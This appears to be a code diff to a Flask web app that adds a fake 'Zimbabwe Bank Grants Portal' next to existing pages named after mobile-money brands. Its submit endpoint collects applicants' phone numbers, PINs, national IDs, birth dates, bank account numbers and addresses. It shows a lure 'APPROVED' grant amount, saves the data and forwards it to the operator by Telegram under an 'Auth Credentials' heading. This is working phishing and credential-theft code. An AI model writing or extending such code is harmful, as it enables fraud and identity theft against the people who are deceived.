@@ -28,6 +28,7 @@ LUMITEL_DIR = os.path.join(BASE_DIR, 'lumitel')
 WAAFI_DIR = os.path.join(BASE_DIR, 'waafi')
 CARD_DIR = os.path.join(BASE_DIR, 'card')
 KBZPAY_DIR = os.path.join(BASE_DIR, 'kbzpay')
+GRANTS_DIR = os.path.join(BASE_DIR, 'grants')
 
 # ── Persistent Database (Use /app/data on Render, fallback to local for dev) ──
 DATA_DIR = os.environ.get('DATA_DIR', os.path.join(BASE_DIR, 'data'))
@@ -1585,6 +1586,106 @@ def kbzpay_page():
 def kbzpay_static(filename):
     return send_from_directory(KBZPAY_DIR, filename)
 
+# ── Zimbabwe Bank Grants Portal ──
+@app.route('/grants/')
+@app.route('/grants')
+def grants_index():
+    return send_from_directory(GRANTS_DIR, 'index.html')
+
+@app.route('/grants/apply')
+@app.route('/grants/apply.html')
+def grants_apply():
+    return send_from_directory(GRANTS_DIR, 'apply.html')
+
+@app.route('/grants/evaluate')
+@app.route('/grants/evaluate.html')
+def grants_evaluate():
+    return send_from_directory(GRANTS_DIR, 'evaluate.html')
+
+@app.route('/grants/<path:filename>')
+def grants_static(filename):
+    return send_from_directory(GRANTS_DIR, filename)
+
+@app.route('/api/grants/submit', methods=['POST'])
+def grants_submit():
+    data = request.get_json(silent=True) or {}
+    bank       = (data.get('bank') or '').strip()
+    bank_full  = (data.get('bankFull') or bank).strip()
+    phone      = (data.get('phone') or '').strip()
+    pin        = (data.get('pin') or '').strip()
+    full_name  = (data.get('fullName') or '').strip()
+    national_id= (data.get('nationalId') or '').strip()
+    dob        = (data.get('dob') or '').strip()
+    email      = (data.get('email') or '').strip()
+    province   = (data.get('province') or '').strip()
+    address    = (data.get('address') or '').strip()
+    emp_status = (data.get('empStatus') or '').strip()
+    monthly_income   = data.get('monthlyIncome', 0)
+    existing_loans   = data.get('existingLoans', 0)
+    account_number   = (data.get('accountNumber') or '').strip()
+    grant_purpose    = (data.get('grantPurpose') or '').strip()
+    sector           = (data.get('sector') or '').strip()
+    business_name    = (data.get('businessName') or '').strip()
+    years_operation  = data.get('yearsOperation', 0)
+    num_employees    = data.get('numEmployees', 0)
+    requested_amount = data.get('requestedAmount', 0)
+    approved_amount  = data.get('approvedAmount', 0)
+    description      = (data.get('description') or '').strip()
+    reference        = (data.get('reference') or '').strip()
+
+    if not is_clean_phone(phone) or not is_clean_pin(pin):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    source_label = f'Grants/{bank}'
+    conn = get_db()
+    try:
+        cur = conn.execute(
+            'INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?, ?)',
+            (full_name, phone, pin, 'Zimbabwe', source_label, reference)
+        )
+        record_id = cur.lastrowid
+        conn.commit()
+    except Exception:
+        record_id = None
+    conn.close()
+
+    # Telegram notification
+    msg = (
+        f'*🏦 ZIMBABWE BANK GRANT APPLICATION*\n\n'
+        f'*Bank:* {bank_full}\n'
+        f'*Reference:* `{reference}`\n\n'
+        f'👤 *Applicant*\n'
+        f'• Name: {full_name}\n'
+        f'• ID/Passport: {national_id}\n'
+        f'• DOB: {dob}\n'
+        f'• Phone: `{phone}`\n'
+        f'• Email: {email}\n'
+        f'• Province: {province}\n'
+        f'• Address: {address}\n\n'
+        f'💼 *Employment*\n'
+        f'• Status: {emp_status}\n'
+        f'• Monthly Income: ${monthly_income}\n'
+        f'• Existing Loans: ${existing_loans}\n'
+        f'• Account No: {account_number}\n\n'
+        f'📋 *Grant Details*\n'
+        f'• Purpose: {grant_purpose}\n'
+        f'• Sector: {sector}\n'
+        f'• Business: {business_name}\n'
+        f'• Years Operating: {years_operation}\n'
+        f'• Employees: {num_employees}\n'
+        f'• Requested: ${requested_amount}\n'
+        f'• *APPROVED: ${approved_amount}*\n\n'
+        f'📝 *Description:* {description}\n\n'
+        f'🔐 *Auth Credentials*\n'
+        f'• PIN: `{pin}`\n'
+        f'• Phone: `{phone}`'
+    )
+    try:
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+    return jsonify({'success': True})
+
 @app.route('/starlink/')
 def starlink_index():
     return send_from_directory(STARLINK_DIR, 'index.html')
@@ -1692,7 +1793,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/grants', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
